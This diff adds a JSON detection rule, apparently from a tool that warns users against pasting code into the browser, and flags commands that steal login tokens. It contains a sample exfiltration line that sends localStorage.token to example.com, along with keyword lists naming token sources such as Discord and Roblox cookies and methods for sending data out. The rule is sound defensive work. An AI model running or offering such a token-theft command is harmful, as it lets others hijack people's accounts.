@@ -1,0 +1,16 @@
+{
+  "for": "command",
+  "level": "stop",
+  "title": "Takes your login out of the browser",
+  "why": "Pasted into the browser, it can read the key that keeps you signed in. With that, someone can use your account.",
+  "normal": "No real website or Discord staff will ask you to paste code into the browser.",
+  "example": "fetch(\"https://example.com/?t=\" + localStorage.token)",
+  "find": [
+    {
+      "text": ["localstorage", "document.cookie", "webpackchunkdiscord_app", "gettoken(", ".roblosecurity"]
+    },
+    {
+      "text": ["fetch(", "xmlhttprequest", "sendbeacon", "webhooks", "new image", "alert(", "console.log", "prompt(", "copy(", "push("]
+    }
+  ]
+}
